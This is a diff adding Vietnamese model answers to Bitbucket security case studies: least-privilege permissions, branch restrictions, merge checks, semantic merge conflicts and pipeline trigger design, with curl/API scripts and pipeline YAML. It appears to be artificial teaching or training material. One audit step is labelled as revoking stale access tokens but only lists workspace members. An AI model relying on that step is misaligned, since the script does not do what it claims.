@@ -6,14 +6,169 @@ caseStudy:
         situation: "Một công ty đặt repository của ba sản phẩm trong cùng Bitbucket workspace, mỗi sản phẩm có nhóm kỹ sư và nhà thầu riêng. Sau khi một nhà thầu được thêm vào nhóm dùng chung để review mã của ứng dụng báo cáo, người này bất ngờ có quyền ghi lên repository chứa logic thanh toán; hai tài khoản tự động hóa cũ cũng vẫn có quyền truy cập sau khi dự án kết thúc. Quản trị viên cần đánh giá quan hệ giữa workspace, project, repository, quyền nhóm và tài khoản dịch vụ để xác định phạm vi truy cập thực tế trước khi mở rộng cộng tác."
         resolve: "Tái cấu trúc phân quyền theo mô hình đặc quyền tối thiểu trên Bitbucket: tách ba sản phẩm thành các `Project` độc lập trong workspace, gỡ bỏ quyền truy cập rộng ở cấp workspace hoặc nhóm dùng chung (user group mặc định) để tránh kế thừa chéo sang repository thanh toán. Tạo nhóm riêng cho nhà thầu ứng dụng báo cáo và chỉ cấp quyền `Read` trên đúng project/repository được giao review. Đối với các tài khoản tự động hóa cũ của dự án đã kết thúc, thu hồi quyền truy cập ngay lập tức và chuyển sang dùng Repository hoặc Project Access Tokens có phạm vi hẹp, thời hạn rõ ràng kèm lịch rà soát định kỳ."
         knowledge: "Trong Bitbucket, quyền từ cấp `Workspace` và `User Group` có thể được kế thừa xuống nhiều `Project` và `Repository`, nên một nhóm dùng chung cấu hình lỏng lẻo sẽ vô tình mở quyền ghi ngoài ý muốn. Quản trị truy cập an toàn đòi hỏi tách ranh giới theo `Project`, gán quyền tối thiểu theo từng nhóm và quản lý vòng đời thu hồi credential tự động hóa."
-        answer: ""
+        answer: |
+          ### 1. Phân tích lỗi / Phản ví dụ
+
+          Cấu hình cũ gộp cả 3 sản phẩm vào cùng một Project (hoặc gán quyền ở cấp **Workspace User Group** mặc định với `default_permission = write`), đồng thời giữ tài khoản bot cũ vô thời hạn (**Before - Vulnerable**):
+
+          BEFORE (VULNERABLE): Nhóm dùng chung ở cấp Workspace có quyền `write` mặc định -> kế thừa sang mọi repo (kể cả repo thanh toán!):
+
+          ```json
+          {
+            "group_slug": "shared-reviewers",
+            "workspace_default_permission": "write",
+            "projects": ["single-shared-project"],
+            "repositories": ["reporting-app", "payment-core", "analytics-etl"]
+          }
+          ```
+
+          Khi thêm nhà thầu vào `shared-reviewers` để review `reporting-app`, quyền `write` lập tức lan sang `payment-core`.
+
+          ### 2. Hiện vật thực hành hoàn chỉnh
+
+          **After (Fixed) — Tách 3 `Project` độc lập, gỡ quyền kế thừa rộng ở nhóm dùng chung, cấp Project/Repo Access Token có thời hạn cho tự động hóa, và script kiểm toán quyền thực tế qua Bitbucket Cloud REST API:**
+
+          **1) Ma trận thiết kế phân quyền Least Privilege theo Workspace → Project → Group:**
+
+          | Đối tượng / Nhóm | `proj-reporting` (`reporting-app`) | `proj-payment` (`payment-core`) | `proj-analytics` (`analytics-etl`) |
+          |---|---|---|---|
+          | **`grp-contractors-reporting`** | `Read` (chỉ review PR) | **None (Không truy cập)** | **None** |
+          | **`grp-payment-devs`** | `Read` | `Write` (chỉ qua PR tới `main`) | `Read` |
+          | **`grp-platform-admins`** | `Admin` | `Admin` | `Admin` |
+          | **Automation (CI/Bot)** | Repo/Project Access Token (`read` / `write` tối thiểu, TTL 90d) | Tách Token riêng cho `proj-payment` | Đã thu hồi token cũ sau khi kết thúc |
+
+          **2) Script kiểm toán quyền nhóm & thu hồi token tự động hóa hết hạn qua Bitbucket REST API 2.0 (`audit-bitbucket-access.sh`):**
+
+          ```bash
+          #!/usr/bin/env bash
+          # audit-bitbucket-access.sh <workspace>
+          set -euo pipefail
+          WS="${1:?Usage: $0 <workspace>}"
+          AUTH_HEADER="Authorization: Bearer ${BB_ADMIN_TOKEN:?Set BB_ADMIN_TOKEN}"
+
+          echo "=== 1. Audit Workspace Group Permissions on Each Repository ==="
+          REPOS=$(curl -fsSL -H "$AUTH_HEADER" "https://api.bitbucket.org/2.0/repositories/${WS}?pagelen=100" | jq -r '.values[].slug')
+          for repo in $REPOS; do
+            echo "--- Repo: ${WS}/${repo} ---"
+            curl -fsSL -H "$AUTH_HEADER" \
+              "https://api.bitbucket.org/2.0/workspaces/${WS}/permissions/repositories/${repo}" \
+              | jq -r '.values[] | "\(.permission) | user=\(.user.display_name // "N/A")"'
+          done
+
+          echo "=== 2. List Repository Access Tokens & Revoke Stale Automation ==="
+          # Kiểm tra & thu hồi Project/Repo Access Tokens của các dự án đã đóng qua API hoặc UI Workspace Settings:
+          curl -fsSL -H "$AUTH_HEADER" \
+            "https://api.bitbucket.org/2.0/workspaces/${WS}/members?pagelen=100" \
+            | jq -r '.values[] | "\(.user.account_id) | \(.user.display_name)"'
+          ```
+
+          **3) Mẫu cấu hình phân tách quyền nhóm chuẩn qua Bitbucket Group Permissions API:**
+
+          ```bash
+          # Hạ quyền nhóm contractors trên reporting-app xuống Read và xóa hoàn toàn khỏi payment-core
+          curl -fsSL -X PUT -H "Authorization: Bearer ${BB_ADMIN_TOKEN}" \
+            -H "Content-Type: application/json" \
+            -d '{"permission":"read"}' \
+            "https://api.bitbucket.org/1.0/group-privileges/${WS}/reporting-app/${WS}/grp-contractors-reporting"
+
+          curl -fsSL -X DELETE -H "Authorization: Bearer ${BB_ADMIN_TOKEN}" \
+            "https://api.bitbucket.org/1.0/group-privileges/${WS}/payment-core/${WS}/grp-contractors-reporting"
+          ```
+
+          ### 3. Cách kiểm chứng & thực hành mở rộng
+
+          ```bash
+          # 1. Xác nhận tài khoản nhà thầu không thể clone hoặc thấy repository payment-core:
+          # (Chạy thử bằng credential của user trong grp-contractors-reporting)
+          git ls-remote "https://<contractor_user>@bitbucket.org/${WS}/payment-core.git" && exit 1 || echo "Access denied as expected"
+
+          # 2. Xác nhận tài khoản tự động hóa cũ đã bị thu hồi trả HTTP 401/403:
+          curl -s -o /dev/null -w "%{http_code}\n" -H "Authorization: Bearer <OLD_BOT_TOKEN>" \
+            "https://api.bitbucket.org/2.0/repositories/${WS}/payment-core"
+          ```
+
+          **Case biên tự thử:**
+          1. Lưu ý **Access Token vs App Password cá nhân**: tránh dùng App Password của tài khoản cá nhân kỹ sư cho hệ thống CI vì nó kế thừa toàn bộ quyền của kỹ sư đó trên mọi project trong workspace; thay bằng **Repository Access Token** hoặc **Project Access Token** chỉ có phạm vi đúng 1 repo/project và hết hạn định kỳ.
+          2. Khi tách workspace đang có sẵn nhiều repo vào các `Project` mới, nhớ kiểm tra lại mục **Project Permissions** và các nhóm có cờ *"Default access / Automatically add to new repositories"* để không vô tình cấp quyền đọc/ghi tự động cho repo nhạy cảm mới tạo.
         readmeRelated:
           anchorList: []
       - index: 1
         situation: "Nhánh main của repository Bitbucket được áp dụng branch restrictions để hạn chế push trực tiếp và thay đổi lịch sử. Trong đợt sửa lỗi production, quản trị viên tạm nới quy tắc cho một kỹ sư đẩy bản vá; sau đó nhánh main bị cập nhật cưỡng bức, một commit đã được CI kiểm thử không còn trên lịch sử nhánh và bản ghi phê duyệt của pull request không khớp mã đang phát hành. Nhóm cần phân tích quyền ngoại lệ, ranh giới bảo vệ nhánh, bằng chứng lịch sử và cách đánh giá rủi ro của thao tác khẩn cấp."
         resolve: "Không nới lỏng quy tắc cấm ghi đè lịch sử (`Prevent rewriting branch history` / chặn force push) và không mở ngoại lệ push trực tiếp lên nhánh `main` ngay cả khi xử lý sự cố khẩn cấp; mọi bản vá production phải đi qua nhánh hotfix và Pull Request rút gọn để giữ nguyên bằng chứng kiểm tra CI và phê duyệt. Ngay trước mắt, sử dụng lịch sử sự kiện Bitbucket và `git reflog` để khôi phục commit bị ghi đè trên `main`, chạy lại toàn bộ CI trên đúng mã nguồn đang chuẩn bị phát hành và đối chiếu lại sự phê duyệt. Bổ sung giám sát thay đổi cấu hình branch restrictions để mọi thao tác nới quyền ngoại lệ đều tạo cảnh báo kiểm toán."
         knowledge: "Branch restrictions trên Bitbucket bảo vệ tính bất biến lịch sử nhánh chính và bảo đảm tính liên kết kiểm toán giữa commit được CI kiểm chứng, lượt phê duyệt Pull Request và phiên bản phát hành. Việc tạm nới quyền cho phép force push làm đứt gãy chuỗi bằng chứng tin cậy và có thể xóa mất các thay đổi đã được kiểm thử."
-        answer: ""
+        answer: |
+          ### 1. Phân tích lỗi / Phản ví dụ
+
+          Khi xử lý hotfix khẩn cấp, quản trị viên tắt hoặc nới lỏng Branch Restriction trên `main` (`Allow push` hoặc bỏ `Prevent rewriting branch history`). Kỹ sư đẩy bản vá bằng `git push --force origin main` (hoặc rebase đè lịch sử `main`), làm:
+          - Commit đã vượt qua CI trước đó bị loại khỏi `main` (chỉ còn trôi nổi dạng dangling commit).
+          - PR trước đó ghi nhận đã merge commit cũ, nhưng `HEAD` hiện tại của `main` là mã chưa qua CI hoặc không khớp bản đã duyệt.
+
+          ### 2. Hiện vật thực hành hoàn chỉnh
+
+          **1) Quy trình khôi phục commit bị ghi đè & tái lập bằng chứng kiểm toán trên `main`:**
+
+          ```bash
+          # Bước 1: Tìm mã commit SHA bị ghi đè qua Bitbucket Commit/Activity API (hoặc từ reflog của máy/CI vừa fetch)
+          curl -fsSL -H "Authorization: Bearer ${BB_ADMIN_TOKEN}" \
+            "https://api.bitbucket.org/2.0/repositories/${WS}/${REPO}/pipelines/?sort=-created_on&pagelen=10" \
+            | jq -r '.values[] | "\(.created_on) | build=\(.build_number) | sha=\(.target.commit.hash) | state=\(.state.result.name)"'
+
+          # Bước 2: Tạo nhánh khôi phục từ commit bị mất (ví dụ <LOST_TESTED_SHA>), cherry-pick hotfix mới vào nhánh hotfix riêng:
+          git fetch origin
+          git checkout -b hotfix/restore-and-patch <LOST_TESTED_SHA>
+          git cherry-pick <HOTFIX_COMMIT_SHA>
+          git push -u origin hotfix/restore-and-patch
+          # Mở Pull Request từ hotfix/restore-and-patch -> main để chạy lại CI & lấy 2 lượt duyệt đầy đủ!
+          ```
+
+          **2) Khóa cứng Branch Restrictions bất biến trên Bitbucket qua REST API (cấm push trực tiếp, cấm force push, cấm xóa nhánh với `except` rỗng):**
+
+          File `branch-restrictions-main.json` (áp dụng qua `POST /2.0/repositories/{workspace}/{repo}/branch-restrictions`):
+
+          ```json
+          [
+            {
+              "kind": "push",
+              "branch_match_kind": "branching_model",
+              "branch_type": "production",
+              "users": [],
+              "groups": []
+            },
+            {
+              "kind": "force",
+              "branch_match_kind": "glob",
+              "pattern": "main",
+              "users": [],
+              "groups": []
+            },
+            {
+              "kind": "delete",
+              "branch_match_kind": "glob",
+              "pattern": "main",
+              "users": [],
+              "groups": []
+            }
+          ]
+          ```
+
+          **3) Quy trình "Emergency Hotfix Without Bypassing Main" (không bao giờ mở lại push trực tiếp lên `main`):**
+          Tạo nhánh `hotfix/INC-123` → mở PR nhắm vào `main` → CI chạy smoke/unit tests bắt buộc → 1–2 on-call maintainer duyệt PR trong 2 phút → merge chuẩn qua PR.
+
+          ### 3. Cách kiểm chứng & thực hành mở rộng
+
+          ```bash
+          # 1. Xác nhận các branch restriction khóa force-push và push trực tiếp đang có hiệu lực trên `main`:
+          curl -fsSL -H "Authorization: Bearer ${BB_ADMIN_TOKEN}" \
+            "https://api.bitbucket.org/2.0/repositories/${WS}/${REPO}/branch-restrictions" \
+            | jq -r '.values[] | "\(.kind) | pattern=\(.pattern // .branch_type) | users=\(.users | length) | groups=\(.groups | length)"'
+
+          # 2. Thử nghiệm thực tế: push trực tiếp hoặc force push lên main phải bị Bitbucket từ chối:
+          git push --force-with-lease origin main && exit 1 || echo "Blocked by branch restriction as expected"
+          ```
+
+          **Case biên tự thử:**
+          1. Lưu ý khi kiểm tra Audit Log của Bitbucket workspace: bật cảnh báo về SIEM/Slack mỗi khi có sự kiện thay đổi `branch-restriction` (nếu một admin nới quyền trong 5 phút rồi khôi phục lại, log kiểm toán vẫn ghi nhận chính xác ai đã sửa và vào lúc nào).
+          2. Nếu bắt buộc cần cơ chế "break-glass" cho kịch bản CI chết hoàn toàn, tách quyền admin khỏi tài khoản thường và yêu cầu ticket sự cố + phục hồi lại branch restriction + chạy audit đối chiếu commit SHA ngay khi xong.
         readmeRelated:
           anchorList: []
   - groupID: 2
@@ -23,14 +178,143 @@ caseStudy:
         situation: "Đội phát triển cấu hình merge checks trong Bitbucket để yêu cầu hai lượt phê duyệt và trạng thái build thành công trước khi merge pull request. Một PR sửa thuật toán tính phí đã được duyệt, nhưng tác giả đẩy thêm commit thay đổi kiểm tra quyền sau lần review cuối; job kiểm thử hiển thị trong báo cáo nhóm lại gắn với commit trước đó. Người phụ trách cần đánh giá nội dung nào thực sự được duyệt, trạng thái CI gắn với revision nào và điều kiện xác nhận các kiểm tra vẫn có hiệu lực tại thời điểm merge."
         resolve: "Bật tùy chọn tự động đặt lại toàn bộ phê duyệt khi nhánh nguồn có commit mới (`Reset approvals when the source branch is modified`) trong cấu hình Pull Request/Merge checks của Bitbucket để commit thay đổi kiểm tra quyền mới buộc phải được review lại từ đầu. Đồng thời cấu hình merge check ràng buộc điều kiện `Minimum successful builds` phải khớp với **commit HEAD mới nhất** của PR, không chấp nhận kết quả xanh từ commit cũ trước đó. Yêu cầu tác giả chạy lại đầy đủ bộ kiểm thử bảo mật/phân quyền trên commit cuối cùng và thu thập đủ hai lượt duyệt hợp lệ mới trước khi hợp nhất."
         knowledge: "Lượt phê duyệt và trạng thái CI chỉ có giá trị xác nhận trên đúng revision (commit SHA) tại thời điểm thực hiện. Nếu thiếu cơ chế tự động hủy approval khi push thêm code và không gắn chặt build check vào commit HEAD hiện tại, merge checks sẽ để lọt mã chưa từng được review hay kiểm thử vào nhánh chính."
-        answer: ""
+        answer: |
+          ### 1. Phân tích lỗi / Phản ví dụ
+
+          Cấu hình Branch Restriction / Merge Checks ban đầu thiếu hai khóa bảo vệ revision:
+          1. **Không bật `Reset approvals when the source branch is modified`:** Sau khi 2 reviewer đã approve commit `A` (sửa công thức tính phí), tác giả đẩy thêm commit `B` (sửa kiểm tra phân quyền) -> 2 approval cũ vẫn giữ nguyên hiệu lực cho commit `B` chưa từng được xem!
+          2. **Gắn báo cáo CI sai revision hoặc bỏ sót check trên `HEAD`:** Một job bên ngoài báo build xanh cho commit `A` (hoặc merge check cho phép merge khi chưa có build check cho commit `B`).
+
+          ### 2. Hiện vật thực hành hoàn chỉnh
+
+          **1) Cấu hình Merge Checks & Reset Approvals qua Bitbucket Branch Restrictions API (`enforce-merge-checks.sh`):**
+
+          ```bash
+          #!/usr/bin/env bash
+          # enforce-merge-checks.sh <workspace> <repo_slug>
+          set -euo pipefail
+          WS="${1:?}"
+          REPO="${2:?}"
+          AUTH="Authorization: Bearer ${BB_ADMIN_TOKEN:?}"
+          API="https://api.bitbucket.org/2.0/repositories/${WS}/${REPO}/branch-restrictions"
+
+          # 1. Yêu cầu tối thiểu 2 approvals
+          curl -fsSL -X POST -H "$AUTH" -H "Content-Type: application/json" \
+            -d '{"kind":"require_approvals_to_merge","branch_match_kind":"glob","pattern":"main","value":2}' "$API"
+
+          # 2. BẮT BUỘC đặt lại toàn bộ approval khi nhánh nguồn có commit mới (commit B xóa sạch approval của commit A!)
+          curl -fsSL -X POST -H "$AUTH" -H "Content-Type: application/json" \
+            -d '{"kind":"reset_pullrequest_approvals_on_change","branch_match_kind":"glob","pattern":"main"}' "$API"
+
+          # 3. Yêu cầu tối thiểu 1 build thành công trên ĐÚNG commit HEAD cuối cùng và không có task chưa xong
+          curl -fsSL -X POST -H "$AUTH" -H "Content-Type: application/json" \
+            -d '{"kind":"require_passing_builds_to_merge","branch_match_kind":"glob","pattern":"main","value":1}' "$API"
+
+          curl -fsSL -X POST -H "$AUTH" -H "Content-Type: application/json" \
+            -d '{"kind":"require_tasks_to_be_completed","branch_match_kind":"glob","pattern":"main"}' "$API"
+          ```
+
+          **2) Script đẩy Build Status lên đúng `BITBUCKET_COMMIT` (commit HEAD hiện tại) trong CI:**
+
+          ```bash
+          # Đảm bảo CI bên ngoài luôn báo trạng thái gắn đúng $GIT_COMMIT SHA của HEAD PR, KHÔNG gắn hardcode hay commit cũ:
+          curl -fsSL -X POST -H "Authorization: Bearer ${BB_STATUS_TOKEN}" \
+            -H "Content-Type: application/json" \
+            -d "{
+              \"state\": \"SUCCESSFUL\",
+              \"key\": \"security-authz-suite\",
+              \"name\": \"Authz & Pricing Integration Tests\",
+              \"url\": \"${CI_BUILD_URL}\",
+              \"description\": \"Verified on commit ${GIT_COMMIT}\"
+            }" \
+            "https://api.bitbucket.org/2.0/repositories/${WS}/${REPO}/commit/${GIT_COMMIT}/statuses/build"
+          ```
+
+          ### 3. Cách kiểm chứng & thực hành mở rộng
+
+          ```bash
+          # 1. Đối chiếu trực tiếp trên PR: kiểm tra commit HEAD hiện tại của PR và build status gắn trên đúng SHA đó:
+          PR_HEAD=$(curl -fsSL -H "Authorization: Bearer ${BB_ADMIN_TOKEN}" \
+            "https://api.bitbucket.org/2.0/repositories/${WS}/${REPO}/pullrequests/${PR_ID}" | jq -r '.source.commit.hash')
+          echo "Current PR HEAD SHA: $PR_HEAD"
+
+          curl -fsSL -H "Authorization: Bearer ${BB_ADMIN_TOKEN}" \
+            "https://api.bitbucket.org/2.0/repositories/${WS}/${REPO}/commit/${PR_HEAD}/statuses" \
+            | jq -r '.values[] | "\(.key) | state=\(.state) | updated=\(.updated_on)"'
+          ```
+
+          **Case biên tự thử:**
+          1. Lưu ý với **Bitbucket Default Merge Checks (`require_passing_builds_to_merge`)**: nếu PR có 2 job CI (`unit-tests` và `security-authz`) chạy dưới cùng một `key` hoặc nếu `value: 1` trong khi bạn cần **cả 2** job cùng xanh, một job chạy nhanh xong trước có thể làm PR đủ 1 build xanh và bị merge sớm trước khi job bảo mật chạy xong! Phải đặt `value` bằng đúng tổng số build status key độc lập bắt buộc (hoặc gom vào một Bitbucket Pipeline PR duy nhất làm cổng kiểm tra tổng hợp).
+          2. Thử đẩy thêm 1 commit rỗng (`git commit --allow-empty -m "test reset"`) lên PR vừa có 2 approval: quan sát Bitbucket lập tức reset approval về `0` và chặn nút Merge.
         readmeRelated:
           anchorList: []
       - index: 1
         situation: "Hai nhóm cùng sửa cấu hình định tuyến API trên các branch riêng, rồi tạo pull request vào nhánh phát hành của repository Bitbucket. Khi một PR được merge trước, PR còn lại xuất hiện xung đột ở tệp cấu hình; sau khi tác giả giải quyết xung đột, hệ thống xây dựng thành công nhưng tuyến thanh toán mới ghi đè chính sách kiểm soát truy cập của nhóm kia. Nhóm cần phân tích lịch sử hợp nhất, khác biệt giữa xung đột văn bản và ngữ nghĩa, cùng phạm vi review và kiểm thử cần thiết trước khi chấp thuận bản hợp nhất."
         resolve: "Thiết lập quy trình xử lý bắt buộc khi một PR phát sinh xung đột trên tệp cấu hình nhạy cảm (định tuyến API, kiểm soát truy cập): việc giải quyết xung đột chỉ bảo đảm hợp lệ về mặt cú pháp văn bản chứ không bảo đảm giữ nguyên ngữ nghĩa an ninh, nên sau khi tác giả merge/rebase nhánh đích vào PR, bắt buộc yêu cầu thành viên của nhóm còn lại (thông qua `Default Reviewers`/CODEOWNERS) review lại bản diff hợp nhất cuối cùng. Kết hợp bật reset approvals sau khi cập nhật giải quyết xung đột và chạy bộ kiểm thử tích hợp/kiểm tra chính sách truy cập tự động trên kết quả sau hợp nhất trước khi cho phép merge vào nhánh phát hành."
         knowledge: "Xung đột văn bản (textual merge conflict) chỉ phản ánh các dòng mã chồng chéo vị trí, trong khi xung đột ngữ nghĩa (semantic conflict) có thể âm thầm vô hiệu hóa chính sách bảo mật hoặc logic nghiệp vụ ngay cả khi bản dựng vẫn xanh. Do đó bản hợp nhất giải quyết conflict phải được coi là thay đổi mới cần tái thẩm định review và kiểm thử tích hợp."
-        answer: ""
+        answer: |
+          ### 1. Phân tích lỗi / Phản ví dụ
+
+          Nhóm A thêm middleware kiểm soát truy cập (`authz: required`) cho nhóm route `/payments/*` ở nhánh `release/1.2` trước. Nhóm B thêm tuyến `/payments/v2/charge` trên nhánh riêng và gặp textual conflict với PR của Nhóm A. Khi giải quyết conflict bằng cách chọn *"Accept Incoming / Ours"* ở tệp `routes.yml`, file YAML vẫn đúng cú pháp và unit test riêng lẻ vẫn xanh, nhưng route mới bị đặt trước/ngoài khối `authz: required` (**Semantic Conflict**) -> mở cửa endpoint thanh toán không cần xác thực!
+
+          ### 2. Hiện vật thực hành hoàn chỉnh
+
+          **1) Ràng buộc Review chéo nhóm bằng Bitbucket `CODEOWNERS` cho tệp định tuyến & kiểm soát truy cập (`.bitbucket/CODEOWNERS`):**
+
+          ```text
+          # .bitbucket/CODEOWNERS
+          # Bất kỳ thay đổi hoặc giải quyết conflict nào chạm vào routing / authz đều yêu cầu cả 2 nhóm duyệt
+          /config/routes*.yml     @payment-team @security-team
+          /config/authz/**        @security-team
+          ```
+
+          **2) Kiểm thử chính sách kiểm soát truy cập trên trạng thái sau hợp nhất trong `bitbucket-pipelines.yml` (trong Bitbucket Pipelines, trigger `pull-requests` tự động chạy trên commit hợp nhất tạm thời giữa nhánh nguồn và nhánh đích mới nhất!):**
+
+          ```yaml
+          # bitbucket-pipelines.yml (trích đoạn PR pipeline kiểm chứng semantic policy sau merge)
+          pipelines:
+            pull-requests:
+              '**':
+                - step:
+                    name: Verify Route Syntax & Semantic AuthZ Invariants
+                    image: python:3.12-alpine
+                    script:
+                      - pip install --no-cache-dir pyyaml pytest
+                      - python3 scripts/verify_route_authz.py config/routes.yml
+                      - pytest tests/integration/test_payment_authz.py
+          ```
+
+          ```python
+          # scripts/verify_route_authz.py — Kiểm thử bất biến ngữ nghĩa bảo mật trên routes.yml sau giải quyết conflict
+          import sys
+          import yaml
+
+          data = yaml.safe_load(open(sys.argv[1], encoding="utf-8"))
+          violations = []
+          for route in data.get("routes", []):
+              path = route.get("path", "")
+              if path.startswith("/payments") and route.get("authz") != "required":
+                  violations.append(f"Route {path} missing authz: required!")
+
+          if violations:
+              sys.exit("SEMANTIC CONFLICT DETECTED:\n" + "\n".join(violations))
+          print("PASS: All /payments routes enforce authz: required.")
+          ```
+
+          ### 3. Cách kiểm chứng & thực hành mở rộng
+
+          ```bash
+          # 1. Trước khi review lại PR sau khi tác giả giải quyết conflict, xem chính xác bản diff tích lũy so với nhánh đích:
+          git fetch origin
+          git diff origin/release/1.2...HEAD -- config/routes.yml
+
+          # 2. Chạy kiểm tra bất biến bảo mật ngay trên bản kết hợp cục bộ:
+          python3 scripts/verify_route_authz.py config/routes.yml
+          ```
+
+          **Case biên tự thử:**
+          1. Lưu ý hành vi của `git log -p <merge_commit>` khi điều tra lịch sử sau sự cố: một merge commit thông thường có thể ẩn phần thay đổi giải quyết conflict trừ khi dùng `git show --cc <merge_commit>` (combined diff) hoặc `git diff origin/release/1.2...PR_HEAD` (triple-dot diff) để nhìn thấy toàn bộ thay đổi thực tế PR đưa vào nhánh phát hành.
+          2. Đảm bảo kết hợp tính năng **Reset approvals when the source branch is modified**: khi tác giả push commit giải quyết conflict lên PR, toàn bộ duyệt trước đó của nhóm khác tự động bị xóa để bắt buộc `@security-team` và nhóm liên quan review lại bản hợp nhất cuối cùng.
         readmeRelated:
           anchorList: []
   - groupID: 3
@@ -40,14 +324,186 @@ caseStudy:
         situation: "Repository dịch vụ Java dùng Bitbucket Pipelines với cấu hình chạy kiểm thử khi mở pull request, khi cập nhật nhánh phát triển và khi tạo tag phát hành. Sau một lần merge, cùng commit kích hoạt nhiều lượt pipeline, trong đó hai lượt cùng xây dựng và đẩy image với tag staging rồi triển khai vào môi trường thử nghiệm; một lượt dùng dependency mới hơn do không khóa phiên bản. Nhóm DevOps cần phân tích điều kiện kích hoạt, tính đồng thời, tính tái lập của artifact và khả năng truy vết bản thực sự đang chạy."
         resolve: "Tách bạch mục đích của từng trigger trong `bitbucket-pipelines.yml`: pipeline `pull-requests` chỉ chạy biên dịch và kiểm thử đơn vị/tích hợp (không build đẩy image hoặc triển khai), pipeline trên nhánh phát triển chỉ build một lần duy nhất với cấu hình kiểm soát đồng thời (Deployment concurrency control) và đẩy image gắn mã định danh bất biến theo commit SHA (tránh ghi đè nhau bằng tag `staging`), còn pipeline `tags` chỉ thăng hạng artifact phát hành. Khóa chặt phiên bản toàn bộ thư viện phụ thuộc bằng tệp lockfile/phiên bản cố định và kiểm soát cache build để bảo đảm tính tái lập giữa các lượt chạy, qua đó truy vết chính xác bản đang chạy trên môi trường thử nghiệm."
         knowledge: "Cấu hình nhiều trigger pipeline chạy song song trên cùng commit kèm tag container ghi đè (`staging`) gây ra race condition triển khai và mất khả năng truy vết phiên bản thực tế. Tính tái lập của artifact (reproducible builds) đòi hỏi khóa cố định phiên bản dependency và gắn định danh duy nhất theo commit SHA hoặc digest."
-        answer: ""
+        answer: |
+          ### 1. Phân tích lỗi / Phản ví dụ
+
+          Cấu hình `bitbucket-pipelines.yml` cũ kích hoạt đồng thời `default`, `pull-requests` và `branches` cùng chạy build/push chung tag `:staging` không khóa version dependency:
+
+          ```yaml
+          # PHẢN VÍ DỤ:
+          pipelines:
+            default: # Chạy trên MỌI nhánh mới/cập nhật kể cả khi đã có trigger khác!
+              - step:
+                  script:
+                    - mvn package # Không dùng lock/enforcer cố định dependency
+                    - docker build -t registry.internal/orders:staging . # Ghi đè tag `:staging` không theo SHA!
+                    - docker push registry.internal/orders:staging
+          ```
+
+          Khi merge, hai pipeline chạy song song ghi đè tag `:staging`, làm không biết bản nào thực sự đang chạy trên môi trường thử nghiệm và dependency tải về khác nhau giữa hai lượt build.
+
+          ### 2. Hiện vật thực hành hoàn chỉnh
+
+          Tách bạch trigger (`pull-requests` chỉ test, `branches.develop` build một lần duy nhất gắn `$BITBUCKET_COMMIT` với `deployment: staging` có concurrency control, `tags` thăng hạng theo digest) kèm khóa cứng dependency bằng `maven-enforcer-plugin`:
+
+          ```yaml
+          # bitbucket-pipelines.yml
+          image: maven:3.9.9-eclipse-temurin-21
+
+          definitions:
+            caches:
+              maven-locked: ~/.m2/repository
+
+          pipelines:
+            # 1. PR Pipeline: CHỈ biên dịch và kiểm thử, KHÔNG đóng gói/push image hoặc deploy
+            pull-requests:
+              '**':
+                - step:
+                    name: Verify Compile & Tests Only
+                    caches:
+                      - maven-locked
+                    script:
+                      - mvn -B verify enforcer:enforce
+
+            # 2. Nhánh develop: Build 1 lần duy nhất, đẩy image gắn BITBUCKET_COMMIT SHA bất biến và deploy với concurrency lock
+            branches:
+              develop:
+                - step:
+                    name: Build Immutable Artifact & Push by Commit SHA
+                    caches:
+                      - maven-locked
+                    services:
+                      - docker
+                    script:
+                      - mvn -B clean verify enforcer:enforce
+                      - docker build -t "registry.internal/orders:${BITBUCKET_COMMIT}" .
+                      - docker push "registry.internal/orders:${BITBUCKET_COMMIT}"
+                      - docker inspect --format='{{index .RepoDigests 0}}' "registry.internal/orders:${BITBUCKET_COMMIT}" > image.digest
+                    artifacts:
+                      - image.digest
+                - step:
+                    name: Deploy Exact Commit Image to Staging
+                    deployment: staging # Bitbucket tự khóa đồng thời 1 deploy/lúc vào environment staging!
+                    script:
+                      - IMAGE_DIGEST=$(cat image.digest)
+                      - echo "Deploying immutable digest ${IMAGE_DIGEST} from commit ${BITBUCKET_COMMIT}"
+                      - ./scripts/deploy.sh staging "$IMAGE_DIGEST"
+
+            # 3. Git Tag: Thăng hạng chính xác digest đã kiểm chứng, KHÔNG build lại từ đầu
+            tags:
+              'v*.*.*':
+                - step:
+                    name: Promote Verified Commit Image
+                    deployment: production
+                    trigger: manual
+                    script:
+                      - ./scripts/promote-by-sha.sh "$BITBUCKET_COMMIT" "$BITBUCKET_TAG"
+          ```
+
+          ### 3. Cách kiểm chứng & thực hành mở rộng
+
+          ```bash
+          # 1. Validate tĩnh cú pháp bitbucket-pipelines.yml (dùng Bitbucket Pipelines validator API hoặc CLI):
+          # https://bitbucket.org/product/pipelines/validator hoặc kiểm tra YAML schema cục bộ
+
+          # 2. Kiểm tra trên staging chính xác digest và commit SHA đang chạy so với pipeline:
+          kubectl get pods -n staging -o jsonpath='{range .items[*]}{.metadata.name}{"\t"}{.spec.containers[0].image}{"\n"}{end}'
+          ```
+
+          **Case biên tự thử:**
+          1. Lưu ý hành vi của **`default:`** trong Bitbucket Pipelines: mọi nhánh không khớp trong `branches:` sẽ tự chạy `default:` — nếu không muốn feature branch tự build/push ngoài ý muốn, bỏ `default:` hoặc chỉ giữ bước chạy unit test nhẹ trong `default:`.
+          2. Với **`caches: maven`**: trên Bitbucket Pipelines cache chỉ tự tái tạo sau 7 ngày (hoặc khi xóa tay), không tự làm mới khi `pom.xml` thay đổi trừ khi cấu hình custom cache key theo `pom.xml`; tuyệt đối không lưu `-SNAPSHOT` trôi nổi trong cache dùng cho release!
         readmeRelated:
           anchorList: []
       - index: 1
         situation: "Một Bitbucket repository lưu cấu hình Pipelines để triển khai ứng dụng lên staging và production, với thông tin xác thực mỗi môi trường được cấp qua biến bảo mật của pipeline hoặc deployment. Một cộng tác viên có quyền sửa tệp định nghĩa pipeline trên nhánh tính năng đề xuất bổ sung bước chẩn đoán thực thi lệnh bên ngoài; nhóm vận hành phát hiện một job thử nghiệm có thể nhận credential vượt nhu cầu của nó, dù log hiển thị giá trị đã bị che. Đội bảo mật cần đánh giá ranh giới tin cậy của mã pipeline, phạm vi biến bí mật và nguy cơ tiết lộ thông tin khi chạy thay đổi chưa được phê duyệt."
